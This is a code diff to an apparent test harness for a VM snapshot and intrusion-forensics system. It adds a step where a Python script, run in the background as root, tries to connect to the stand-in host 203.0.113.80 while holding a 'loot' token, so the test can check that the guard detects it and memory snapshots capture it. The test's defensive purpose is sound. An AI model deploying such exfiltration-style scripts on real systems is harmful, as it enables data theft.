@@ -132,7 +132,18 @@ export async function prove({ cluster, directory, copies = 5, saves = 100, say =
     check("nothing the attacker left alone is reported", !told.removed.includes("/srv/payments/customers.csv") && ![...told.added, ...told.changed].some((f) => f.path.startsWith("/srv/")));
 
     if (cluster.guarded) {
-      say("\n7. An attacker who changes the kernel, compared from this server");
+      say("\n7. A program that tries to get out, saved as it tries");
+      const thief = await copy(start), loot = `loot-${randomBytes(9).toString("hex")}`, line = `import socket,sys\ns=sys.stdin.read()\ntry: socket.create_connection(("203.0.113.80",80),timeout=4)\nexcept OSError: pass`;
+      const tried = new Promise((ok) => thief.guard.tell((t) => ok([t, performance.now()]))); await cluster.client.machine.fs.write(thief.machine, "/tmp/send.py", new TextEncoder().encode(line), { user: "root" });
+      await sh(thief, `echo ${loot} > /tmp/loot; setsid python3 /tmp/send.py </tmp/loot >/dev/null 2>&1 &`); const [t, since] = await within(tried, "its try to get out", 30);
+      const act = await cluster.caught(thief.machine, { attacker: "prove", moment: "act" }, since); points.push(act.point); ours.point.add(act.point.id); for (const d of Object.values(act.point.disks ?? {})) ours.disk.add(d);
+      await sleep(6000); const later = await save(thief); await drop(thief); const spot = { cluster, from: start, watch: (kind, id) => ours[kind].add(id), word: loot };
+      const inAct = await within(recall({ ...spot, to: act.point }), "searching the moment", 120), after = await within(recall({ ...spot, to: later }), "searching the moment after", 120), one = inAct.programs.find((p) => p.found && p.command.startsWith("python3 /tmp/send.py"));
+      check("the machine stood still and was saved while the program still tried", Boolean(one), `${t.to}, port ${t.port}: held ${act.behind} ms after the guard told of it`);
+      check("what it was about to send is in its memory", Boolean(one?.holds.some((h) => h.includes(loot))), one ? one.command : "not found");
+      check("a save made after it had ended holds no such program", !after.programs.some((p) => p.command.includes("send.py")));
+
+      say("\n8. An attacker who changes the kernel, compared from this server");
       const bad = await copy(start), look = (c) => checkKernel({ cluster, copy: c, from: start, watch: (kind, id) => ours[kind].add(id) }), size = (k) => (k.unread ? k.unread : `${Math.round(k.bytes / 1e6)} MB compared in ${k.ms} ms`);
       const clean = await look(bad); check("an untouched copy has the kernel of the first save, to the last byte", clean.same, size(clean));
       const ask = async (c) => JSON.parse((await tool(cluster, c.machine, "memory", "\n")).out).programs, bare = async (c) => checkPrograms({ cluster, copy: c, from: start, all: await ask(c), again: () => ask(c) });
@@ -149,7 +160,7 @@ export async function prove({ cluster, directory, copies = 5, saves = 100, say =
     }
   } catch (e) { check("all steps ran", false, e.message); }
 
-  say(`\n${cluster.guarded ? 8 : 7}. What is left behind`);
+  say(`\n${cluster.guarded ? 9 : 7}. What is left behind`);
   say(`  Removing ${points.length} saves and all else...`);
   for (const c of [...open.values()]) await within(cluster.remove(c.machine, c.guard), "removing a copy").catch((e) => say(`  ${e.message}`));
   for (const p of points) await within(client.point.remove(p), "removing a save").catch((e) => say(`  ${e.message}`));
